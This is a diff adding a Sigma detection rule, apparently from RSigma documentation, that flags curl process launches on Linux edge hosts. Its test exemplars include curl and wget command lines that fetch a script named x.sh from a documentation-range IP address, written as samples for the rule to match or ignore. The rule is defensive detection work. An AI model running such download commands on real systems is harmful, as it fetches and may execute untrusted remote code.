@@ -1,0 +1,31 @@
+title: Suspicious Curl
+id: 7d4e1a2b-3c5f-4e6a-8b9c-0d1e2f3a4b55
+status: test
+description: Detects curl on a Linux edge host, where interactive downloads should not happen.
+author: RSigma docs
+date: 2026-11-29
+tags:
+    - attack.command-and-control
+    - attack.t1071.001
+logsource:
+    category: process_creation
+    product: linux
+detection:
+    selection:
+        Image: /usr/bin/curl
+    condition: selection
+falsepositives:
+    - Health checks run from cron
+level: high
+custom_attributes:
+    rsigma.exemplars:
+        - name: 'curl fetches a payload'
+          expect: match
+          event:
+              Image: /usr/bin/curl
+              CommandLine: 'curl -s http://203.0.113.50/x.sh'
+        - name: 'wget is a different rule'
+          expect: no-match
+          event:
+              Image: /usr/bin/wget
+              CommandLine: 'wget http://203.0.113.50/x.sh'
